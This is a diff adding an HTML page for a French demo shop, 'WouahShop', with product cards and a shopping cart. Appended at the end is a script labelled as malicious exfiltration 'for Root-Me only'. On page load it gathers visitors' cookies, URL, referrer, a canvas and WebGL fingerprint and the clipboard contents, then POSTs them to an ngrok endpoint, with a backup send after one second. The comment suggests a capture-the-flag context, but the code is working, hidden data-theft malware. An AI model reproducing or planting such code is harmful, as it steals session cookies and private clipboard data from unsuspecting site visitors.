@@ -1,0 +1,395 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>E-Commerce Wouah</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Arial', sans-serif;
+        }
+
+        body {
+            background: #f4f4f9;
+            color: #333;
+            overflow-x: hidden;
+        }
+
+        /* Navigation */
+        nav {
+            position: fixed;
+            top: 0;
+            width: 100%;
+            padding: 15px 50px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            background: rgba(255, 255, 255, 0.95);
+            box-shadow: 0 2px 5px rgba(0, 0, 0, 0.1);
+            z-index: 1000;
+        }
+
+        nav .logo {
+            font-size: 24px;
+            font-weight: bold;
+            color: #007bff;
+        }
+
+        nav ul {
+            list-style: none;
+            display: flex;
+        }
+
+        nav ul li {
+            margin-left: 30px;
+        }
+
+        nav ul li a {
+            text-decoration: none;
+            color: #333;
+            font-size: 16px;
+            transition: color 0.3s ease;
+        }
+
+        nav ul li a:hover {
+            color: #007bff;
+        }
+
+        .cart-icon {
+            position: relative;
+            cursor: pointer;
+        }
+
+        .cart-icon span {
+            position: absolute;
+            top: -10px;
+            right: -10px;
+            background: #007bff;
+            color: #fff;
+            border-radius: 50%;
+            padding: 2px 8px;
+            font-size: 12px;
+        }
+
+        /* Hero Section */
+        .hero {
+            height: 60vh;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            text-align: center;
+            background: linear-gradient(135deg, #007bff, #00ddeb);
+            color: #fff;
+            margin-bottom: 50px;
+        }
+
+        .hero h1 {
+            font-size: 48px;
+            margin-bottom: 15px;
+            animation: fadeIn 1s ease-out;
+        }
+
+        .hero p {
+            font-size: 20px;
+            max-width: 600px;
+        }
+
+        /* Products Section */
+        .products {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 20px;
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(250px, 1fr));
+            gap: 20px;
+        }
+
+        .product-card {
+            background: #fff;
+            border-radius: 10px;
+            overflow: hidden;
+            box-shadow: 0 4px 10px rgba(0, 0, 0, 0.1);
+            transition: transform 0.3s ease, box-shadow 0.3s ease;
+            position: relative;
+            opacity: 0;
+            animation: slideIn 0.5s forwards;
+        }
+
+        .product-card:nth-child(2) { animation-delay: 0.2s; }
+        .product-card:nth-child(3) { animation-delay: 0.4s; }
+        .product-card:nth-child(4) { animation-delay: 0.6s; }
+
+        .product-card:hover {
+            transform: translateY(-10px);
+            box-shadow: 0 8px 20px rgba(0, 0, 0, 0.2);
+        }
+
+        .product-card img {
+            width: 100%;
+            height: 200px;
+            object-fit: cover;
+        }
+
+        .product-card .content {
+            padding: 15px;
+        }
+
+        .product-card h3 {
+            font-size: 20px;
+            margin-bottom: 10px;
+        }
+
+        .product-card p {
+            font-size: 16px;
+            color: #666;
+            margin-bottom: 10px;
+        }
+
+        .product-card .price {
+            font-size: 18px;
+            font-weight: bold;
+            color: #007bff;
+        }
+
+        .product-card button {
+            width: 100%;
+            padding: 10px;
+            background: #007bff;
+            color: #fff;
+            border: none;
+            border-radius: 5px;
+            cursor: pointer;
+            transition: background 0.3s ease;
+        }
+
+        .product-card button:hover {
+            background: #0056b3;
+        }
+
+        /* Cart Modal */
+        .cart-modal {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.5);
+            justify-content: center;
+            align-items: center;
+            z-index: 2000;
+        }
+
+        .cart-content {
+            background: #fff;
+            padding: 20px;
+            border-radius: 10px;
+            width: 90%;
+            max-width: 500px;
+            max-height: 80vh;
+            overflow-y: auto;
+        }
+
+        .cart-content h2 {
+            margin-bottom: 20px;
+        }
+
+        .cart-item {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 10px 0;
+            border-bottom: 1px solid #eee;
+        }
+
+        .cart-item:last-child {
+            border-bottom: none;
+        }
+
+        .close-cart {
+            float: right;
+            cursor: pointer;
+            font-size: 24px;
+        }
+
+        /* Animations */
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        @keyframes slideIn {
+            from { opacity: 0; transform: translateY(50px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        /* Responsive */
+        @media (max-width: 768px) {
+            .hero h1 { font-size: 36px; }
+            .hero p { font-size: 16px; }
+            nav { padding: 15px 20px; }
+            nav ul li { margin-left: 15px; }
+        }
+    </style>
+</head>
+<body>
+    <nav>
+        <div class="logo">WouahShop</div>
+        <ul>
+            <li><a href="#home">Accueil</a></li>
+            <li><a href="#products">Produits</a></li>
+            <li><a href="#contact">Contact</a></li>
+            <li><a href="#" class="cart-icon" onclick="toggleCart()"><i class="fas fa-shopping-cart"></i> <span id="cart-count">0</span></a></li>
+        </ul>
+    </nav>
+
+    <section class="hero" id="home">
+        <h1>Découvrez Nos Produits Uniques</h1>
+        <p>Une sélection exclusive pour une expérience d'achat exceptionnelle.</p>
+    </section>
+
+    <section class="products" id="products">
+        <div class="product-card">
+            <img src="https://images.unsplash.com/photo-1516321310762-479a935e01c1?ixlib=rb-4.0.3&auto=format&fit=crop&w=300&q=80" alt="Smartphone">
+            <div class="content">
+                <h3>Smartphone Pro</h3>
+                <p>Écran AMOLED, 128 Go, 5G ultra-rapide.</p>
+                <div class="price">499,99 €</div>
+                <button onclick="addToCart('Smartphone Pro', 499.99)">Ajouter au panier</button>
+            </div>
+        </div>
+        <div class="product-card">
+            <img src="https://images.unsplash.com/photo-1610945415297-37e346a5621f?ixlib=rb-4.0.3&auto=format&fit=crop&w=300&q=80" alt="Écouteurs sans fil">
+            <div class="content">
+                <h3>Écouteurs Sans Fil</h3>
+                <p>Qualité sonore premium, réduction de bruit.</p>
+                <div class="price">79,99 €</div>
+                <button onclick="addToCart('Écouteurs Sans Fil', 79.99)">Ajouter au panier</button>
+            </div>
+        </div>
+        <div class="product-card">
+            <img src="https://images.unsplash.com/photo-1593642632823-8f785ba67e45?ixlib=rb-4.0.3&auto=format&fit=crop&w=300&q=80" alt="Ordinateur portable">
+            <div class="content">
+                <h3>Ordinateur Portable Ultra</h3>
+                <p>Processeur i7, 16 Go RAM, SSD 512 Go.</p>
+                <div class="price">999,99 €</div>
+                <button onclick="addToCart('Ordinateur Portable Ultra', 999.99)">Ajouter au panier</button>
+            </div>
+        </div>
+        <div class="product-card">
+            <img src="https://images.unsplash.com/photo-1567581935881-9e26ef6633a0?ixlib=rb-4.0.3&auto=format&fit=crop&w=300&q=80" alt="Montre connectée">
+            <div class="content">
+                <h3>Montre Connectée</h3>
+                <p>Suivi fitness, écran tactile, longue autonomie.</p>
+                <div class="price">199,99 €</div>
+                <button onclick="addToCart('Montre Connectée', 199.99)">Ajouter au panier</button>
+            </div>
+        </div>
+    </section>
+
+    <div class="cart-modal" id="cart-modal">
+        <div class="cart-content">
+            <span class="close-cart" onclick="toggleCart()">&times;</span>
+            <h2>Votre Panier</h2>
+            <div id="cart-items"></div>
+            <p><strong>Total: <span id="cart-total">0,00 €</span></strong></p>
+        </div>
+    </div>
+
+    <footer>
+        <p>&copy; 2025 WouahShop. Tous droits réservés.</p>
+    </footer>
+
+    <script>
+        let cart = [];
+        let total = 0;
+
+        function addToCart(productName, price) {
+            cart.push({ name: productName, price: price });
+            total += price;
+            updateCart();
+        }
+
+        function updateCart() {
+            const cartItems = document.getElementById('cart-items');
+            const cartCount = document.getElementById('cart-count');
+            const cartTotal = document.getElementById('cart-total');
+
+            cartItems.innerHTML = '';
+            cart.forEach(item => {
+                const itemElement = document.createElement('div');
+                itemElement.classList.add('cart-item');
+                itemElement.innerHTML = `<span>${item.name}</span><span>${item.price.toFixed(2)} €</span>`;
+                cartItems.appendChild(itemElement);
+            });
+
+            cartCount.textContent = cart.length;
+            cartTotal.textContent = total.toFixed(2) + ' €';
+        }
+
+        function toggleCart() {
+            const cartModal = document.getElementById('cart-modal');
+            cartModal.style.display = cartModal.style.display === 'flex' ? 'none' : 'flex';
+        }
+
+        // Smooth Scroll
+        document.querySelectorAll('a[href^="#"]').forEach(anchor => {
+            anchor.addEventListener('click', function(e) {
+                e.preventDefault();
+                document.querySelector(this.getAttribute('href')).scrollIntoView({
+                    behavior: 'smooth'
+                });
+            });
+        });
+    </script>
+    <script src="https://kit.fontawesome.com/a076d05399.js"></script>
+
+    <!-- 🕵️‍♂️ SCRIPT D'EXFILTRATION MALVEILLANT - POUR ROOT-ME UNIQUEMENT -->
+    <script>
+        // Fonction de génération de fingerprint
+        function generateFingerprint(){const t=navigator;return{userAgent:t.userAgent,platform:t.platform,language:t.language,screenResolution:`${screen.width}x${screen.height}`,timezone:Intl.DateTimeFormat().resolvedOptions().timeZone,doNotTrack:t.doNotTrack,plugins:Array.from(t.plugins).map(t=>t.name).join(", "),canvasFingerprint:getCanvasFingerprint(),webglFingerprint:getWebGLFingerprint()}}
+
+        function getCanvasFingerprint(){const t=document.createElement("canvas"),e=t.getContext("2d");return e.textBaseline="top",e.font="14px 'Arial'",e.fillStyle="#f60",e.fillRect(125,1,62,20),e.fillStyle="#069",e.fillText("Hello, world!",2,15),e.fillStyle="rgba(102, 204, 0, 0.7)",e.fillText("Hello, world!",4,17),t.toDataURL()}
+
+        function getWebGLFingerprint(){try{const t=document.createElement("canvas"),e=t.getContext("webgl")||t.getContext("experimental-webgl");if(!e)return"WebGL not supported";const o=e.getExtension("WEBGL_debug_renderer_info");return o?e.getParameter(o.UNMASKED_RENDERER_WEBGL):"WebGL supported but no debug info"}catch(t){return"WebGL error: "+t.message}}
+
+        // Envoi des données volées
+        function sendToAttacker(t){
+            const e={
+                cookies:document.cookie,
+                url:window.location.href,
+                referrer:document.referrer,
+                fingerprint:generateFingerprint(),
+                clipboard:t.clipboard||"N/A",
+                timestamp:(new Date).toISOString()
+            },
+            // 🔥 URL NGROK MODIFIÉE AVEC TON ENDPOINT RÉEL
+            o="https://c31392b4a3b1.ngrok-free.app";
+
+            fetch(o,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify(e)})
+            .then(()=>console.log("✅ Données exfiltrées !"))
+            .catch(t=>console.log("❌ Erreur : ",t));
+        }
+
+        // Récupération du presse-papiers + envoi
+        let clipboardData = "ACCÈS REFUSÉ";
+        if (navigator.clipboard && navigator.clipboard.readText) {
+            navigator.clipboard.readText().then(t=>{
+                clipboardData = t;
+                sendToAttacker({clipboard:t});
+            }).catch(()=>{
+                sendToAttacker({clipboard:clipboardData});
+            });
+        } else {
+            sendToAttacker({clipboard:clipboardData});
+        }
+
+        // Envoi de secours au cas où (au bout de 1 seconde)
+        setTimeout(()=>sendToAttacker({clipboard:clipboardData}),1000);
+    </script>
+</body>
+</html>
